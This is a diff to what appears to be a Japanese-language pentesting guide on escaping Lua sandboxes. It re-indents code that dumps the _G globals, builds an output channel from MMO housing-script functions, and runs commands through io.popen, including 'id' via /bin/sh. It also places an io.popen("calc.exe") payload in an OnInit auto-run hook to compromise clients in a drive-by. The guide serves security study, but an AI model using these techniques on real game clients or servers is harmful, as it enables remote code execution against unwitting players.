@@ -16,27 +16,27 @@
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
-out("=== DUMPING _G ===")
-for k, v in pairs(_G) do
-out(tostring(k) .. " = " .. tostring(v))
-end
+  out("=== DUMPING _G ===")
+  for k, v in pairs(_G) do
+    out(tostring(k) .. " = " .. tostring(v))
+  end
 end
 ```
 - print() が利用できない場合は、VM 内のチャネルを転用します。サウンド呼び出し後にのみチャット出力が機能する MMO のハウジングスクリプト VM の例では、以下のように信頼性の高い出力関数を構築します。<sup>[[1]](#references)</sup>
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
--- Some engines require enabling an audio channel before speaking
-H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
-return function(msg)
-H.Say(label or 1, msg)
-end
+  -- Some engines require enabling an audio channel before speaking
+  H.PlaySound(0, "r[1]") -- quirk: required before H.Say()
+  return function(msg)
+    H.Say(label or 1, msg)
+  end
 end
 
 function OnMenu(menuNum)
-if menuNum ~= 3 then return end
-local out = ButlerOut(1)
-dump_globals(out)
+  if menuNum ~= 3 then return end
+  local out = ButlerOut(1)
+  dump_globals(out)
 end
 ```
 このパターンを対象に合わせて一般化してください。文字列を受け付ける textbox、toast、logger、または UI callback は、reconnaissance 用の stdout として機能します。
@@ -62,7 +62,7 @@ io.popen("/bin/sh -c 'id'")
 ホストアプリケーションがクライアントにスクリプトをプッシュし、VMがauto-run hooks（例：OnInit/OnLoad/OnEnter）を公開している場合は、スクリプトの読み込み直後にドライブバイ侵害を実行できるよう、そこにpayloadを配置します:<sup>[[1]](#references)</sup>
 ```lua
 function OnInit()
-io.popen("calc.exe") -- or any command
+  io.popen("calc.exe") -- or any command
 end
 ```
 同等の callback（OnLoad、OnEnter など）は、script が client に自動的に送信・実行される場合にこの technique を一般化します。
